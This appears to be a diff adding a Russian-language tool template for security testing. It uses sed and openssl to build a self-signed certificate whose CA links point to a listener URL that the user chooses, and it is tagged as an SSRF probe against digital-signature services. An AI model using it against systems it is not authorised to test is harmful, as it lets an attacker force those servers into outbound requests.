@@ -1,0 +1,24 @@
+description:
+  Генерирует простой самоподписной сертификат с ссылками на УЦ.
+  Создаст файл конфигурации gen.cnf и сертификат cert.cer в текущей директории
+
+author: vinzekatze
+tags:
+  - digital signature
+  - certificate
+  - ssrf
+
+arguments:
+  server:
+    description: URL прослуживающего сервера без слеша в конце (например, http://exapmle.com:9090)
+    replacer: __URL__
+
+file_1:
+  path: attcs/esign/gen.cnf
+  replacer: '#config#'
+  description: файл конфигурации сертификата
+
+shell: bash
+script: |-
+  sed 's#__LISTNER__#__URL__#g' #config# > gen.cnf
+  openssl req -x509 -newkey rsa:2048 -sha256 -nodes -days 365 -config gen.cnf -keyout /dev/null -out cert.cer
